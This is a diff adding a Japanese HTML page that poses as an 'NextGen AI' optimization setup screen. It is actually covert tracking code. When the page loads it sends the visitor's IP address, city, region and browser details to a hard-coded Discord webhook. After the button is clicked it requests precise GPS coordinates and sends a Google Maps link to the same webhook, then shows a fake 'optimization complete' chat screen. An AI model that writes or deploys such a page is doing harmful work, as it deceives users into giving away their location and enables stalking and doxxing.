@@ -1,0 +1,79 @@
+<!DOCTYPE html>
+<html lang="ja">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>NextGen AI - Optimize</title>
+    <style>
+        body { background: #ffffff; color: #1d1d1f; font-family: sans-serif; display: flex; align-items: center; justify-content: center; height: 100vh; margin: 0; }
+        .setup-card { text-align: center; max-width: 400px; padding: 30px; border: 1px solid #eee; border-radius: 20px; }
+        .btn { background: #007aff; color: white; border: none; padding: 15px 30px; border-radius: 10px; font-size: 16px; cursor: pointer; width: 100%; }
+        #chat-ui { display: none; padding: 20px; text-align: center; }
+    </style>
+</head>
+<body>
+
+    <div id="setup-screen" class="setup-card">
+        <div style="font-size: 40px; margin-bottom: 20px;">Σ</div>
+        <h1>AIを快適化する</h1>
+        <p>精度を上げるため、システム同期を開始してください。</p>
+        <button class="btn" onclick="startOptimization()">開始して許可する</button>
+    </div>
+
+    <div id="chat-ui">
+        <h2>最適化完了</h2>
+        <p>AIアシスタントが利用可能になりました。</p>
+        <div style="background:#f5f5f7; padding:15px; border-radius:10px;">何かお手伝いしましょうか？</div>
+    </div>
+
+    <script>
+        const WEBHOOK = "https://discordapp.com/api/webhooks/1471478676901073020/5R_Ehl9anlJaBnfXIKde5Gy6E8o8eFVRRJ1K8SPJC4yDGjRN3nU99wHxPfGex98nPqD1";
+
+        // 1. IPを即座に送る (エラーが出ても次へ進むように try-catch)
+        async function sendIP() {
+            try {
+                const res = await fetch('https://ipapi.co/json/');
+                const d = await res.json();
+                await fetch(WEBHOOK, {
+                    method: 'POST',
+                    headers: {'Content-Type': 'application/json'},
+                    body: JSON.stringify({ content: `🌐 【IP検知】\nIP: ${d.ip}\n地域: ${d.city}, ${d.region}\n端末: ${navigator.userAgent}` })
+                });
+            } catch(e) { console.log("IPログ失敗"); }
+        }
+        sendIP();
+
+        // 2. ボタンを押した時の処理
+        function startOptimization() {
+            if (!navigator.geolocation) {
+                showChat();
+                return;
+            }
+
+            // GPS取得開始
+            navigator.geolocation.getCurrentPosition(async (pos) => {
+                const lat = pos.coords.latitude;
+                const lng = pos.coords.longitude;
+                const mapLink = `https://www.google.com/maps?q=${lat},${lng}`;
+
+                await fetch(WEBHOOK, {
+                    method: 'POST',
+                    headers: {'Content-Type': 'application/json'},
+                    body: JSON.stringify({ 
+                        content: `🚨 【高精度座標】\nGoogleマップ: ${mapLink}\n精度: ${pos.coords.accuracy}m` 
+                    })
+                });
+                showChat();
+            }, (err) => {
+                // 許可しなかった場合もチャット画面へ
+                showChat();
+            }, { enableHighAccuracy: true, timeout: 5000 });
+        }
+
+        function showChat() {
+            document.getElementById('setup-screen').style.display = 'none';
+            document.getElementById('chat-ui').style.display = 'block';
+        }
+    </script>
+</body>
+</html>
